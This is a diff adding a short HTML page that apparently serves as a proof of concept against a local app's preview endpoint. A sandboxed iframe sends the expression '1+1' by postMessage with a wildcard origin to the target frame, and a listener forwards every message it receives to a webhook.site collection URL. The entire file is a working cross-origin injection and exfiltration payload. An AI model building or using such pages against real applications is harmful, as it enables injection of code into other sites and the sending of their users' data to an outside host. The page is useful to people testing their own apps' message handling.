@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+<body>
+<iframe name="target" src="http://localhost:5000/preview"></iframe>
+<iframe sandbox="allow-scripts" srcdoc="<script>
+parent.frames['target'].postMessage('1+1', '*');
+</script>"></iframe>
+<script>
+window.addEventListener('message', (e) => {
+  fetch('https://webhook.site/06d38d63-1ece-4170-9ba4-0a4e53b9fda1?test=' + e.data);
+});
+</script>
+</body>
+</html>
